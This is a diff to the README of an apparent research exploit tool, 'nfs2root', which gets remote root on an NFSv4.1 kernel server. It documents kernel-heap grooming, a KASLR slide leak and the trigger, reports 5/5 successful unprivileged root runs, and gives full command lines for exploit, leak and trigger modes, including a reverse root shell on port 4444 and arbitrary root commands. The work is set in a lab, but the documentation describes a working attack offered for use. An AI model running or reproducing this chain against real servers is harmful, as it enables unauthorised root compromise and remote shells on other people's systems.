@@ -17,7 +17,8 @@ wire-only.
 
 | Fact | Evidence |
 | --- | --- |
-| 5/6 end-to-end root runs, 10-15 s each | `experiments/tf2_i{34,36,37,38,39}.log` |
+| **5/5** end-to-end root runs, 5.1-6.3 s each, merged harness | `experiments/tf2_final_1.jsonl`, `experiments/tf2_merged2_{1..4}.jsonl` |
+| 5/6 end-to-end root runs, 10-15 s each (pre-merge build) | `experiments/tf2_i{34,36,37,38,39}.log` |
 | proof `uid=0 ... CapEff=000001ffffffffff` written by the UMH helper | i34/i39 `[ROOT] proof` |
 | **no privilege needed**: harness as uid 1000, no sudo, ROOT in 8.8 s | `experiments/tf2_i40.{log,jsonl}` |
 | **shell mode**: reverse root shell connects (`root@nfs2root-lab:/#`) | `experiments/tf2_i49_shell.evidence.txt`, `tf2_i59.{log,jsonl}` |
@@ -32,16 +33,20 @@ Two payload modes (`TF_PAYLOAD`):
 
 Honest caveats:
 
-* The shell currently lives ~0.1 s: the same trigger also trips
+* The shell currently lives ~0.1 s by default: the same trigger also trips
   `kernel BUG at lib/list_debug.c:59` in `nfsd4_conn_lost` and the oopsing
   thread dies holding `cl_lock`, so the only vCPU is lost.  The root command
-  path (`/tmp/tf_cmd` -> `/srv/nfs/shared/out`) is usable today; an interactive
-  session needs that post-trigger cleanup fixed.
-* The chain is a heap/timing lottery.  The remote slide groom is the sensitive
-  step: measured 5/6 on 2026-11-28, but 0/4 on 2026-11-29 while the shared host
-  was at load ~365 (same code, same snapshot).  With the slide forced to the
-  snapshot constant (`TF_SLIDE_FORCE=0x3ac00000`) every phase up to the trigger
-  reproduces (i48-i55).
+  path (`/tmp/tf_cmd` -> `/srv/nfs/shared/out`) is usable today.  A longer-lived
+  configuration (early control-transport close, drain, helper that never
+  returns) was measured once, box alive >=120 s and `uid=0` shell, but it is
+  not the default: `experiments/tf2_s3_findings.md`.
+* The chain remains a heap/page-allocation lottery, but the dominant failure
+  mode is fixed (see Stability below): the pre-fix build measured 5/6 on
+  2026-11-28 and 0/4 on 2026-11-29 at host load ~365 (same code, same
+  snapshot); the merged harness then measured **5/5 remote-only**.  Very high
+  host load remains the main external risk.  With the slide forced
+  (`TF_SLIDE_FORCE=0x3ac00000`) every phase up to the trigger reproduces
+  (i48-i55).
 * Cross-VM (attacker in another VM) is **not** solved: xv2 gets the right slide
   and then times out on an RPC while `laundromat_main` spins (inst-1).
 
@@ -118,22 +123,39 @@ server executes `/bin/sh -c 'id > /srv/nfs/shared/r'` as `root`.
 
 ## Usage
 
-Oracle-assisted end-to-end chain (development build):
+One entrypoint, `nfs2root.py`.  It is remote-only by default and delegates the
+endgame to `experiments/tf2_endgame2.py` (single implementation, no fork):
 
 ```sh
-python3 nfs2root_final.py <host> [port] --ssh-user <user> --ssh-pass <pass>
-python3 nfs2root_final.py <host> [port] --ssh-user <user> --ssh-pass <pass> --cleanup
+./nfs2root.py <host>                       # remote-only root, proof file
+./nfs2root.py <host> [port] [MODE]         # MODE: exploit (default), leak,
+                                           #       trigger, slideonly, march,
+                                           #       probe, bigwin
 ```
 
-The SSH oracle is only used to read the KASLR slide (`/proc/kallsyms`), locate
-the session/conn objects (`/proc/kcore`) and verify each spray.  `--no-oracle`
-prints the recon it would need and does not attack.
-
-Stage-1 primitive (forge a slot and leak kernel heap through it):
+Endgame payload and knobs:
 
 ```sh
-python3 nfs2root_poc.py <host> [port] --slide <kaslr-slide> --leak --spray 8
+./nfs2root.py 10.0.3.50 exploit --payload shell --shell-port 4444
+./nfs2root.py 10.0.3.50 exploit --retries 3 --pre 48 --filler 96 --warmup 1
+./nfs2root.py 10.0.3.50 exploit --cmd 'id > /srv/nfs/shared/out'
 ```
+
+Stage-1 primitive (forge a slot, leak kernel heap through it, or only sweep the
+trigger):
+
+```sh
+./nfs2root.py 10.0.3.50 leak --slide 0x3aa00000 --spray 8
+./nfs2root.py 10.0.3.50 trigger --cached 80 --cached 100
+```
+
+Instrumented runs (kcore/kallsyms scoring, forced slide) are explicitly
+labelled and require root: `--kc [--slide-force truth|<hex>]`.  They never
+feed a decision but they are **not** remote-only runs.
+
+The legacy command lines keep working: `--ssh-user/--ssh-pass/--cleanup/
+--no-oracle` are accepted and ignored with a warning, and `--leak` is an alias
+for `MODE=leak`.  `./nfs2root.py --help` documents every flag.
 
 ## Test environment
 
@@ -164,11 +186,13 @@ privileged LXC container serving the NFSv4.1 export (`./lab/lab.sh up`).
 
 ## Status
 
-The earlier "oracle-assisted" build (`nfs2root_final.py`, `nfs2root_poc.py`)
-is superseded by `experiments/tf2_endgame2.py`, which needs no oracle at all:
+`nfs2root.py` replaces the two former root scripts.  The endgame it drives
+needs no oracle at all:
 
-* remote-only chain: validated, 5/6 root runs, unprivileged attacker process
-  (see the Result section and `experiments/tf2_endgame2.py`);
+* remote-only chain: **5/5** root runs with the merged harness, unprivileged
+  attacker process (`experiments/tf2_final_1.jsonl`,
+  `experiments/tf2_merged2_{1..4}.jsonl`); the pre-merge build measured 5/6
+  (`experiments/STATUS.md`, `experiments/tf2_stability_findings.md`);
 * KASLR slide: voted from one leaked page, `r3x3` (>=3 hits, best >= 3x the
   runner-up), 0 false accepts on 6167 labelled windows;
 * payload: proof (`id`) or reverse root shell (`shell`);
@@ -183,10 +207,13 @@ in [`experiments/STATUS.md`](experiments/STATUS.md),
 
 ## Files
 
-* `nfs2root_final.py` — oracle-assisted chain driver (superseded, kept for the
-  record).
-* `nfs2root_poc.py` — protocol helpers and the stage-1 forge/leak primitive.
-* `experiments/tf2_endgame2.py` — the remote-only endgame (payload modes).
+* `nfs2root.py` — the unified entrypoint: exploit / leak / trigger / debug
+  modes, one CLI, remote-only by default.
+* `experiments/tf2_endgame2.py` — the remote-only endgame it drives (payload
+  modes, groom, late-S/forge retry).
+* `experiments/legacy/nfs2root_final.py`, `experiments/legacy/nfs2root_poc.py`
+  — the former root scripts, archived for the historical experiment drivers
+  that still import them.  New work uses `nfs2root.py`.
 * `experiments/tf2_payload.sh` — helper script installed as
   `/srv/nfs/shared/x` (proof, one-shot root command, reverse shell).
 * `experiments/tf2_drive.sh` — unprivileged run driver (inst-1 only).
